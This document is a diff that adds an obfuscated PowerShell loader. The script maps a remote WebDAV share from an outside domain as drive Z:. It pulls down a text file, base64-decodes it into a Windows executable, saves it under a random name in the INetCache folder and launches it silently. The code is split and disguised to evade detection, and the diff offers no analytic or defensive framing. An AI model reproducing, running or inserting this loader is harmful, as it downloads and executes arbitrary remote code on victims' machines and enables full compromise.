@@ -1,0 +1,42 @@
+$FrIrOm  = 'lamzy45hdi3j.en-us-neurowave.com'
+$mzOCo = '15416409-9335-40be-b0c0-f202e2956e3b'
+$axCA  = 'wJZctTcX4kSf3cF68cE.txt'
+$x3Ise4i  = ''
+$Asybi   = 'Z:'
+$I6PrVZ = &("Join-Pa"+"th") $env:LOCALAPPDATA 'Microsoft\Windows\INetCache'
+$dOl6cR  = '\\' + $FrIrOm + '@SSL\DavWWWRoot\' + $mzOCo
+
+$HoUX = Ne`w-Object -ComObject WScript.Network
+if ([IO.Directory]::Exists(($Asybi + '\'))) {
+    $HoUX.RemoveNetworkDrive($Asybi, ([math]::Pi -gt 3), (!0))
+}
+$HoUX.MapNetworkDrive($Asybi, $dOl6cR, ($env:COMPUTERNAME.Length -lt 0))
+
+$TD4fw2XF = (76 - 76)
+while (-not [IO.Directory]::Exists(($Asybi + '\')) -and $TD4fw2XF -lt 50) {
+    &("Start-Sle"+"ep") -Milliseconds 100
+    $TD4fw2XF++
+}
+
+$FTZXmqU = "$Asybi\$axCA"
+$HxyL   = -join ((48..57) + (97..102) | Get-Ran`dom -Count 12 | foreach { [char]$_ })
+$wWC83 = &("Join"+"-Path") $I6PrVZ ($HxyL + '.exe')
+
+$wREZTJjD = [IO.File]::ReadAllBytes($FTZXmqU)
+$HoUX.RemoveNetworkDrive($Asybi, (1 -band 1), (1 -band 1))
+
+if ($wREZTJjD.Length -ge (99 - 97) -and $wREZTJjD[0] -eq 0x4D -and $wREZTJjD[1] -eq 0x5A) {
+    $rNVYz = $wREZTJjD
+} else {
+    $XPJHPGC = [Text.Encoding]::ASCII.GetString($wREZTJjD) -replace '[^A-Za-z0-9+/=]', ''
+    $rNVYz  = [Convert]::FromBase64String($XPJHPGC)
+}
+
+if ($rNVYz.Length -lt (47 - 45) -or $rNVYz[0] -ne 0x4D -or $rNVYz[1] -ne 0x5A) { throw 'not MZ' }
+[IO.File]::WriteAllBytes($wWC83, $rNVYz)
+
+$Rfpg = &("New-O"+"bject") System.Diagnostics.ProcessStartInfo
+$Rfpg.FileName        = $wWC83
+$Rfpg.Arguments       = $x3Ise4i
+$Rfpg.UseShellExecute = ($null -ne $null)
+[System.Diagnostics.Process]::Start($Rfpg) | &("Out-Nu"+"ll")
